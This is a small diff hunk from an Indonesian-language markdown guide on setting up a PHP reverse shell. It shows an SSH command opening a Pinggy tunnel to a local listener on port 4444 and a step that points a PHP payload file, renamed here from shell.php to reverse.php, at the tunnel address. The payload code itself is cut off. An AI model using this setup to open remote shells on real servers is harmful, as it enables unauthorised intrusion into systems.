@@ -47,7 +47,7 @@ ssh -p 443 -R0:localhost:4444 tcp@a.pinggy.io
 >   `tcp://kojxi-180-243-0-83.run.pinggy-free.link:33621`
 
 ### Langkah 3: Konfigurasi File PHP
-Sesuaikan file `shell.php` (payload) dengan alamat domain dan *port* yang diberikan oleh Pinggy pada Langkah 2.
+Sesuaikan file `reverse.php` (payload) dengan alamat domain dan *port* yang diberikan oleh Pinggy pada Langkah 2.
 
 ```php
 <?php
